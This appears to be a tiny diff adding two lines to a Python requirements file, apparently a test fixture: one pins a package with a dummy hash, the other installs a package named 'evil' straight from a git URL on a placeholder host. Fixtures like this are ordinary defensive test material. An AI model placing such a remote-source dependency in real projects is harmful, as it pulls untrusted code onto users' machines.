@@ -1,0 +1,2 @@
+a==1 --hash
+sha256:00 evil @ git+https://h.example/x
